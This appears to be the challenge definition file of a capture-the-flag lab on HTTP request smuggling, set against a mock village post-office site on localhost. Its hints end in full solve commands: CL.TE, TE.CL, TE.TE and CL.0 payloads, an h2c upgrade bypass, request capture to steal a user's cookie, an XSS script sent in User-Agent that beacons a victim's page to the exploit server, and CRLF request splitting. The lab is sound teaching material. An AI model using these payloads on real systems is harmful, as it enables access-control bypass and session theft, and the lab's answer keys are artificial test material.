@@ -1,0 +1,212 @@
+{
+  "id": "request-smuggling",
+  "order": 280,
+  "title": "HTTP request smuggling",
+  "flag_prefix": "smuggle",
+  "app": "Poste Restante",
+  "app_kind": "a village post office's website",
+  "summary": "A hand-written counter in front of six departments and an nginx in front of three more. A connection that is only checked once, a header spelled with underscores, CL.TE, TE.CL, a Transfer-Encoding only one side understands, a body the archive never reads, an upgrade to HTTP/2 that nginx waves through, a header the counter adds and nobody is supposed to know, another customer's request pinned on a notice board, a script delivered in a header, and a second request written inside an address.",
+  "stack": [
+    "Python (the counter and the departments)",
+    "nginx",
+    "hypercorn (HTTP/2)",
+    "headless Chromium"
+  ],
+  "compose": "request-smuggling",
+  "services": [
+    {
+      "name": "Poste Restante",
+      "url": "http://127.0.0.1:8540"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8541"
+    },
+    {
+      "name": "The new counter",
+      "url": "http://127.0.0.1:8542"
+    }
+  ],
+  "brief": [
+    "Poste Restante is the website of the sub-post office at Combe Hollow. Customers never talk to a department: a counter stands in front, reads each request, decides whether it may go through and passes it on, over one connection per department that everybody's requests share. The old counter was written by hand in 2011. The new one is an nginx, and three departments have moved behind it.",
+    "Request smuggling is what happens when the counter and a department disagree about where a request ends. What the counter took for the end of your request, the department reads as the beginning of the next one, and the next one may be yours or another customer's. The disagreements here are the classic ones (Content-Length against chunks, both ways round, and a header only one of the two understands) and the ones that still turn up behind current software: a body nobody reads, an upgrade to HTTP/2, a line break in an address, a header spelled with underscores."
+  ],
+  "rules": [
+    "In scope: Poste Restante on 127.0.0.1:8540 (the old counter) and on 127.0.0.1:8542 (the new counter, an nginx). The exploit server on localhost:8541 is your own site.",
+    "Flags look like FLAG{smuggle_xxxxxxxx} and are dealt again for every new container.",
+    "/about says how the counter works. The counter and the departments are in the repository, labs/request-smuggling/app/ (counter.py, offices.py, wire.py), and the new counter's rules in labs/request-smuggling/docker/nginx.conf, for when you want to read how each of them decides where a request ends.",
+    "A browser and curl fix the lengths of a request for you, so most of these cannot be sent with them. Send the bytes as you write them: Burp Repeater with Update Content-Length switched off, nc, or the sender in the repository: python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'GET / HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\n\\r\\n'. With -c it counts the bytes of a text, in decimal and in hexadecimal.",
+    "The counter keeps one line to each department. What you leave on a line is taken by the next request to that department, yours or somebody else's. When a department does not answer for six seconds the counter hangs up and dials again, which also clears the line.",
+    "Try every request on yourself first. One that is wrong by a byte usually shows as a 400, a 405 or a six-second wait on the request that follows.",
+    "Two customers call in when you ask them from the exploit server. Store any page first: the panel wants one, and they do not open it. Agnes opens /letters/ and Bertrand opens /stamps/, each signed in, in a real browser (Chromium), and stays two seconds.",
+    "Broke something? `docker compose restart request-smuggling` puts everything back. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "tunnel",
+      "tier": "easy",
+      "points": 100,
+      "title": "The telegraph room",
+      "where": "/telegrams/",
+      "objective": "The back office of the telegraph room, /telegrams/admin, has today's cipher for money orders by wire. The counter does not serve back offices. Read the cipher.",
+      "hints": [
+        "Ask for /telegrams/admin and the counter says no. Then read what the telegrams page and /about say about how a telegram is taken down: the counter does something for telegrams that it does for no other department.",
+        "After the first request of a connection it joins you to the telegraph room and stands aside. So the counter's rules are applied to the first request, and only to that one. The telegraph room ends every answer with Connection: close, so a browser or curl hangs up and comes back on a new connection, which is checked again. Nothing says the second request has to wait for the first answer: write both, one after the other, and send them together.",
+        "python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'GET /telegrams/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\n\\r\\nGET /telegrams/admin HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\n\\r\\n' | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Connection-state attack: the front end validates only the first request of a connection",
+      "ref": "#state"
+    },
+    {
+      "id": "underscore",
+      "tier": "easy",
+      "points": 100,
+      "title": "Who is at the terminal",
+      "where": "/pensions/ledger",
+      "objective": "The pensions ledger, /pensions/ledger, opens for the postmaster and for nobody else. Be the postmaster.",
+      "hints": [
+        "The ledger says which header the staff terminal uses, and what it reads there for your request. Send that header yourself and look at what the ledger reads then.",
+        "The counter takes X-Remote-User out of what customers send. The ledger is a WSGI program: it is never shown a header's name, it is handed a variable called HTTP_X_REMOTE_USER, the name in capitals with every dash turned into an underscore. Another name ends up in that variable too, and the counter has never heard of it.",
+        "curl -s http://127.0.0.1:8540/pensions/ledger -H 'X_Remote_User: postmaster' | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Header names with underscores: the front end strips X-Remote-User, CGI and WSGI servers file X_Remote_User under the same variable",
+      "ref": "#underscores"
+    },
+    {
+      "id": "clte",
+      "tier": "easy",
+      "points": 100,
+      "title": "The dead-letter cupboard",
+      "where": "/letters/",
+      "objective": "The back office of letters, /letters/admin, is not served at the counter. Get the letters department to answer it anyway.",
+      "hints": [
+        "First find out who reads what. Send a POST with both a Content-Length and Transfer-Encoding: chunked, and a body that is a chunk cut short. If the answer takes six seconds and is a 504, somebody behind the counter reads chunks and is waiting for the rest: python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'POST /letters/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 4\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n1\\r\\nA\\r\\nX'",
+        "The counter went by Content-Length and passed four bytes on. The department reads chunks, so it stops at the empty chunk, the 0, and whatever follows stays on the line as the beginning of the next request. Put a G there and ask for /letters/ again: the department complains about a method called GGET. Now put the first lines of a request there, and end it with a header that swallows the request line of whoever comes next.",
+        "python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'POST /letters/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 45\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\nGET /letters/admin HTTP/1.1\\r\\nX-Ignore: X' 'GET /letters/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\n\\r\\n' | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "CL.TE: the front end goes by Content-Length, the back end by Transfer-Encoding",
+      "ref": "#clte"
+    },
+    {
+      "id": "tecl",
+      "tier": "medium",
+      "points": 200,
+      "title": "The cancelling stamp",
+      "where": "/stamps/",
+      "objective": "The same at stamps, /stamps/admin, where the counter and the department read the other way round. This back office is also particular about who it answers.",
+      "hints": [
+        "The probe from letters is refused here at once: this counter reads chunks itself. Try the other probe, an empty chunk and a Content-Length one byte longer. Six seconds and a 504 mean the department goes by Content-Length and waits for a byte the counter never passed on: python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'POST /stamps/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 6\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\nX'",
+        "The counter reads chunks, so the smuggled request travels inside one. The Content-Length covers only the line with the chunk's size (its digits and the line break), so the department stops there and reads the chunk as the next request. Give the smuggled request a Content-Length a few bytes longer than what follows it, or the department answers it straight away and nobody is there to hear. Then read what the back office says about the Host it wants. python3 labs/request-smuggling/scripts/raw.py -c counts a chunk for you.",
+        "python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'POST /stamps/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 4\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n47\\r\\nPOST /stamps/admin HTTP/1.1\\r\\nHost: localhost\\r\\nContent-Length: 15\\r\\n\\r\\nx=1\\r\\n0\\r\\n\\r\\n' 'GET /stamps/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\n\\r\\n' | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "TE.CL: the front end goes by Transfer-Encoding, the back end by Content-Length",
+      "ref": "#tecl"
+    },
+    {
+      "id": "tete",
+      "tier": "medium",
+      "points": 200,
+      "title": "The night safe",
+      "where": "/savings/",
+      "objective": "The back office of savings, /savings/admin. Here the counter and the department read a request the same way, until one of them is talked out of it.",
+      "hints": [
+        "Both probes come straight back at savings: the counter and the department both read chunks, and neither is left waiting. Smuggling needs them to disagree, so one of the two has to stop seeing the Transfer-Encoding header while the other still does.",
+        "Ways of writing it that one reader accepts and another does not: the header twice with different values, or a value that only contains the word, like xchunked. Add one to the second probe and send it. The one that takes six seconds is the one that made the department fall back to Content-Length: python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'POST /savings/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 6\\r\\nTransfer-Encoding: chunked\\r\\nTransfer-encoding: cow\\r\\n\\r\\n0\\r\\n\\r\\nX'",
+        "python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'POST /savings/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 4\\r\\nTransfer-Encoding: chunked\\r\\nTransfer-encoding: cow\\r\\n\\r\\n37\\r\\nPOST /savings/admin HTTP/1.1\\r\\nContent-Length: 15\\r\\n\\r\\nx=1\\r\\n0\\r\\n\\r\\n' 'GET /savings/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\n\\r\\n' | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "TE.TE: both ends support Transfer-Encoding, and an obfuscated header makes one of them ignore it",
+      "ref": "#tete"
+    },
+    {
+      "id": "cl0",
+      "tier": "medium",
+      "points": 200,
+      "title": "The strongroom",
+      "where": "the new counter, /archive/",
+      "objective": "The new counter is an nginx. It reads every request properly and it refuses /archive/admin. Read the back office of the archive.",
+      "hints": [
+        "nginx will not be confused about lengths, so look at what stands behind it. The archive hands out files. What does a program that hands out files do with the body of a POST?",
+        "Nothing: it answers without reading it. nginx keeps one line open to the archive and uses it for the next request, and the body nobody read is still on it. No Transfer-Encoding anywhere: Content-Length for nginx, nothing for the archive, CL.0. The body is the beginning of the next request, so write it like one.",
+        "python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8542 'POST /archive/circular-1987.txt HTTP/1.1\\r\\nHost: 127.0.0.1:8542\\r\\nContent-Length: 40\\r\\n\\r\\nGET /archive/admin HTTP/1.1\\r\\nX-Ignore: X' 'GET /archive/ HTTP/1.1\\r\\nHost: 127.0.0.1:8542\\r\\n\\r\\n' | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "CL.0: the back end never reads the body, and the front end reuses the connection",
+      "ref": "#cl0"
+    },
+    {
+      "id": "h2c",
+      "tier": "medium",
+      "points": 200,
+      "title": "The queue display",
+      "where": "the new counter, /live/",
+      "objective": "nginx refuses /live/admin as well. Read the back office of the queue display.",
+      "hints": [
+        "The queue page says the new counter passes on whatever a browser asks to switch to. That is the recipe for WebSockets: the Upgrade and Connection headers are handed to the program behind. WebSocket is not the only thing a connection can be upgraded to.",
+        "Upgrade: h2c asks for HTTP/2 in clear text. If the program behind speaks it, it answers 101 Switching Protocols, and from then on nginx only moves bytes. The requests that follow on that connection are HTTP/2 frames nginx never reads, so its rule for /live/admin never sees them. curl asks for the upgrade with --http2 and sends a second address down the same connection.",
+        "curl -s --http2 http://127.0.0.1:8542/live/ http://127.0.0.1:8542/live/admin | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "h2c smuggling: the proxy forwards Upgrade: h2c and then tunnels HTTP/2 it does not inspect",
+      "ref": "#h2c"
+    },
+    {
+      "id": "rewrite",
+      "tier": "hard",
+      "points": 300,
+      "title": "The counter's stamp",
+      "where": "/parcels/",
+      "objective": "The back office of parcels, /parcels/admin, opens only when the counter's own stamp on a request says who is asking. Find out what the counter stamps on a request, and stamp yours.",
+      "hints": [
+        "Parcels reads requests the way letters does. Smuggle the back office the same way and read what it answers: it talks about a stamp, and about what yours says.",
+        "The stamp is one of the headers the counter adds at the end of every request, and you never see those. Unless a page prints what it was sent: the parcel search does. Smuggle a POST to /parcels/search with q= last and a Content-Length much longer than its body. The department takes the rest from the next request on the line, as the counter passed it on, headers and all. Make that next request long, with a body of padding that ends in a blank line, so there is enough of it and the leftover is thrown away.",
+        "r() { python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 \"$@\"; }; S=$(r 'POST /parcels/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 110\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\nPOST /parcels/search HTTP/1.1\\r\\nContent-Type: application/x-www-form-urlencoded\\r\\nContent-Length: 400\\r\\n\\r\\nq=' \"POST /parcels/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 604\\r\\n\\r\\n$(head -c 600 /dev/zero | tr '\\0' a)\\r\\n\\r\\n\" | grep -o 'X-Hatch-[0-9a-f]*' | head -1); echo \"$S\"; r \"POST /parcels/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 73\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\nGET /parcels/admin HTTP/1.1\\r\\n${S}: postmaster\\r\\nX-Ignore: X\" 'GET /parcels/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\n\\r\\n' | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Revealing how the front end rewrites requests through a page that reflects its input, then sending the header yourself",
+      "ref": "#rewriting"
+    },
+    {
+      "id": "capture",
+      "tier": "hard",
+      "points": 300,
+      "title": "The board in the porch",
+      "where": "/letters/",
+      "objective": "Agnes rents box 14 and calls for her mail when you ask her to. There is a registered letter in her box, /letters/box. Read it.",
+      "hints": [
+        "The board in the porch keeps whatever is pinned on it and shows it to everybody. What would a notice look like if its text went on past the end of your request?",
+        "Smuggle a POST to /letters/notes with text= last and a Content-Length longer than what you send. The department fills the rest from the next request on the line. Ask Agnes to call in, and do not ask for anything at letters yourself before she has. Too short, and the notice stops before her Cookie header. Too long, and the department waits for bytes that never come and nothing is pinned up. Close in from both sides.",
+        "r() { python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 \"$@\"; }; curl -s -o /dev/null http://localhost:8541/_/save -d path=/x -d body=x; for L in 500 600 700 800 900; do r 'POST /letters/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 120\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\nPOST /letters/notes HTTP/1.1\\r\\nContent-Type: application/x-www-form-urlencoded\\r\\nContent-Length: '$L'\\r\\n\\r\\nname=me&text=' > /dev/null; curl -s -o /dev/null http://localhost:8541/_/deliver -d victim=agnes -d path=/x; sleep 8; C=$(curl -s http://127.0.0.1:8540/letters/ | grep -o 'pr_letters=[0-9a-f]\\{32\\}' | head -1); [ -n \"$C\" ] && break; done; curl -s http://127.0.0.1:8540/letters/box -H \"Cookie: $C\" | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Capturing another user's request: a smuggled request that stores whatever follows it on the connection",
+      "ref": "#capture"
+    },
+    {
+      "id": "deliver",
+      "tier": "hard",
+      "points": 300,
+      "title": "Bertrand's stamp book",
+      "where": "/stamps/",
+      "objective": "Bertrand keeps a stamp book, /stamps/book, and looks at the new issues when you ask him to. His misprinted halfpenny is insured. Read the policy number.",
+      "hints": [
+        "The stamps page prints one thing about every visitor exactly as it arrived. Find it: curl -s http://127.0.0.1:8540/stamps/ -A '<i>x</i>' | grep '<i>'",
+        "Nobody can make Bertrand's browser send a User-Agent of your choosing. A smuggled request can carry any header, and its answer goes to whoever asks next. Smuggle a GET for /stamps/ whose User-Agent is a script and ask Bertrand to call in: he is handed the answer to your request. His cookie is HttpOnly, so have the script fetch /stamps/book and send what it reads to your server.",
+        "curl -s -o /dev/null http://localhost:8541/_/clear -d ''; curl -s -o /dev/null http://localhost:8541/_/save -d path=/x -d body=x; python3 labs/request-smuggling/scripts/raw.py 127.0.0.1:8540 'POST /stamps/ HTTP/1.1\\r\\nHost: 127.0.0.1:8540\\r\\nContent-Length: 4\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\nb4\\r\\nGET /stamps/ HTTP/1.1\\r\\nUser-Agent: <script>fetch(\"/stamps/book\").then(r=>r.text()).then(t=>navigator.sendBeacon(\"http://localhost:8541/book\",t))</script>\\r\\nContent-Length: 15\\r\\n\\r\\nx=1\\r\\n0\\r\\n\\r\\n' > /dev/null; curl -s -o /dev/null http://localhost:8541/_/deliver -d victim=bertrand -d path=/x; sleep 8; curl -s http://localhost:8541/_/state.json | grep -o 'FLAG{[^}]*}' | sort -u"
+      ],
+      "technique": "Delivering reflected XSS through a smuggled request: a header no victim could be made to send",
+      "ref": "#deliver"
+    },
+    {
+      "id": "split",
+      "tier": "final",
+      "points": 500,
+      "title": "The officer's desk",
+      "where": "the new counter, /customs/",
+      "objective": "A parcel you declare at customs is held until the officer releases it, and the officer's desk answers only from inside the building. Get your parcel released and read the code it is handed over against.",
+      "hints": [
+        "Read the archive first: one circular says how a parcel is released, from where, and what the new counter tells customs about every request. Then look at how an address reaches customs. Declare a parcel and ask for /customs/parcel/NUMBER%20HTTP/1.1%0d%0aX-Ignore:%20x with its number. It still finds your parcel.",
+        "nginx decoded the address and wrote it into the request line it sends to customs, line break included. So the request line ends where you say, and what follows is yours to write: headers, a blank line, and then a whole second request with its own X-Real-IP and its own body. nginx's rules looked at one address, the first. You are never shown the answer to the second request: look at your parcel afterwards.",
+        "P=$(curl -s -o /dev/null -w '%{redirect_url}' http://127.0.0.1:8542/customs/declare -d contents=Tea | grep -o 'CH[0-9A-F]*$'); curl -s -o /dev/null \"http://127.0.0.1:8542/customs/none%20HTTP/1.1%0d%0aHost:%20customs%0d%0a%0d%0aPOST%20/customs/admin/release%20HTTP/1.1%0d%0aHost:%20customs%0d%0aX-Real-IP:%20127.0.0.1%0d%0aContent-Type:%20application/x-www-form-urlencoded%0d%0aContent-Length:%2017%0d%0a%0d%0aparcel=${P}GET%20/customs/none\"; sleep 1; curl -s http://127.0.0.1:8542/customs/parcel/$P | grep -o 'FLAG{[^}]*}'"
+      ],
+      "technique": "Request splitting: a line break in a decoded path that nginx writes into the upstream request ($uri in proxy_pass)",
+      "ref": "#splitting"
+    }
+  ]
+}
